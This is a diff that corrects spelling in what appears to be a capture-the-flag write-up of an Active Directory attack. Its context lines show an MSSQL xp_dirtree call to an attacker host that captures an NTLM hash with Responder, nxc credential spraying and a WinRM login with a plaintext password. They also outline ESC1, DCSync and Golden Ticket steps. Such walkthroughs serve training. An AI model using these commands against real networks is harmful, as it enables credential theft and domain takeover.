@@ -163,7 +163,7 @@ Calling a remote resource from MSSQL
 xp_dirtree \\10.10.15.221\Share\hello
 ```
 
-On reponder captured `svc_sql` Net-NTLMv2 hash
+Responder captured `svc_sql` Net-NTLMv2 hash
 
 ![](screenshots/13.png)
 
@@ -208,7 +208,7 @@ nxc smb DC -u users.txt -p 'REGGIE1234ronnie' --continue-on-success
 
 No result
 
-Checking other services find out `sql_svc` have permisison over WinRM
+Checking other services find out `sql_svc` have permission over WinRM
 
 ```
 nxc winrm DC -u 'sql_svc' -p 'REGGIE1234ronnie'
@@ -360,7 +360,7 @@ user.txt: `cb3a28ec48fd6aea85fe2066b5c0c1eb`
 
 End: 2026-12-08 11:40
 
-Post explotation
+Post-exploitation
 
 Abuse Domain Admin DCSync rights to disclose `krbtgt` account NT hash and kerberos keys
 
@@ -452,4 +452,4 @@ Total time: 2h
 - Capture SQL service account hash via MSSQL `xp_dirtree` pointing at attacker system running rogue SMB server (responder) 
 - Reading SQLserver logs -> Disclose credential in history log
 - Abusing ESC1 template -> Administrator
-- Post exploitation & persistance, Golden Ticket
+- Post exploitation & persistence, Golden Ticket
